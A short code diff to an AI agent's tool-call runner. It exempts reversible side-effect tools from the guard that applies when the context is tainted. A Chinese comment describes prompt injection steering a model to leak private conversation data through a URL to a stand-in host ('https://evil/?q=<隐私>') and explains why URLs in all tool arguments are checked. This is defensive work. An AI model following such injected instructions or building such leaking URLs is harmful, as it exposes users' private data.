@@ -500,7 +500,7 @@ export class Runner {
         run.results[call.id] = { text: `INVALID_JSON：工具参数不是合法的 JSON，请重新生成完整参数。收到：${call.arguments.slice(0, 500)}`, isError: true };
         continue;
       }
-      const guarded = !!tool.sideEffect && tainted;
+      const guarded = !!tool.sideEffect && !tool.reversible && tainted;
       // 读网页本身没有副作用，但网址可以把对话内容带出去（注入的指令让模型访问 https://evil/?q=<隐私>）。
       // 不只是 fetch_webpage：自定义工具、只读的 MCP 工具参数里的网址一样检查
       let exfil: string | null = null;
